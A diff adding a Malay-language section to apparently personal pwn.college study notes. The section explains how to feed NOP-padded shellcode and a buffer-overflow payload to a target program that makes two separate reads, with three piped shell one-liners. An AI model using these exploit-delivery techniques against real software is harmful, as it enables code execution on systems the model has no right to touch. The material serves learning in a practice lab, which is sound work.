@@ -630,6 +630,53 @@ payload = nop_sled + shellcode
 
 Dalam pwn.college, program bagitahu address setiap run — NOP sled tak kritikal, tapi kena faham konsep untuk dunia sebenar.
 
+### Hantar Dua Input Berasingan ke Program
+
+Bila program buat **dua kali read** (cth: shellcode dulu, pastu overflow payload), kena pastikan first read dapat exactly saiz yang dia minta — kalau tak, dia telan payload sekali sama.
+
+```text
+Tanpa padding (shellcode = 60 bytes):
+Pipe: [60b shellcode][104b padding][8b addr]
+      ↑─────────────────────────────────────── first read(4096) telan semua
+      second read: kosong → 0 bytes ❌
+
+Dengan padding (shellcode = 4096 bytes):
+Pipe: [4096b shellcode+NOP][1b \n][104b payload]
+      ↑──────────────────── first read(4096) ambil ni je
+                            ↑────────────────── second read dapat ni ✓
+```
+
+**Cara 1 — ljust dalam Python:**
+
+```bash
+python3 -c "
+import sys
+sc = open('shell.raw', 'rb').read()
+sc = sc.ljust(0x1000, b'\x90')        # pad dengan NOP sampai 4096 bytes
+payload = b'A'*OFFSET + addr
+sys.stdout.buffer.write(sc + b'\n' + payload)
+" | /challenge/target
+```
+
+**Cara 2 — group commands dengan kurungan:**
+
+```bash
+(python3 -c "import sys; sys.stdout.buffer.write(open('shell.raw','rb').read().ljust(0x1000, b'\x90'))"; \
+ echo; \
+ python3 -c "import sys; sys.stdout.buffer.write(b'A'*OFFSET + addr)") \
+| /challenge/target
+```
+
+`echo` = hantar `\n` untuk "Press enter to continue" prompt.
+
+**Cara 3 — file berasingan:**
+
+```bash
+python3 -c "open('sc.bin','wb').write(open('shell.raw','rb').read().ljust(0x1000, b'\x90'))"
+python3 -c "open('pay.bin','wb').write(b'A'*OFFSET + addr)"
+cat sc.bin <(echo) pay.bin | /challenge/target
+```
+
 ### Convert ASCII ke hex
 
 ```bash
